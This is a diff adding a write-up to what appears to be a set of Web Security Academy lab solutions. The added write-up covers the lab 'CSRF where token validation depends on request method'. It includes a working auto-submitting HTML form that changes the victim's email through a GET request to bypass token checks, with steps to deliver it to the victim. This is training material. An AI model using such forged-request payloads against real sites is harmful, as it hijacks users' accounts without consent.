@@ -14,8 +14,27 @@
         <script>
             document.forms[0].submit();
         </script>
+
     </body>
 </html>
 ```
+**-> Once stored, deliver the exploit to victim** <br>
+### The lab is solved ✅<br><br>
+## Lab: CSRF where token validation depends on request method
+
+### Soln:
+**-> Login with the given creds and open my account and go to the exploit server** <br>
+**-> Now inspect that page in burp and check for the html template for the email section** <br>
+```
+<form class="change-email-form" name="email" action="https://0ac700f6045ce12180a00390005f00be.web-security-academy.net/my-account/change-email" method="GET">
+          <input required type="email" name="email" value="fdgf@gmail.com">
+          <input required type="hidden" name="csrf" value="JOdPxUAYfve87nIdk3kadPMFuoccPHX0">
+</form>
+
+<script>
+        document.forms[0].submit();
+</script>
+```
+**-> As it attempts to block CSRF attacks, so there will be a token validation so to skip that we use GET request** <br>
 **-> Once stored, deliver the exploit to victim** <br>
 ### The lab is solved ✅<br><br>
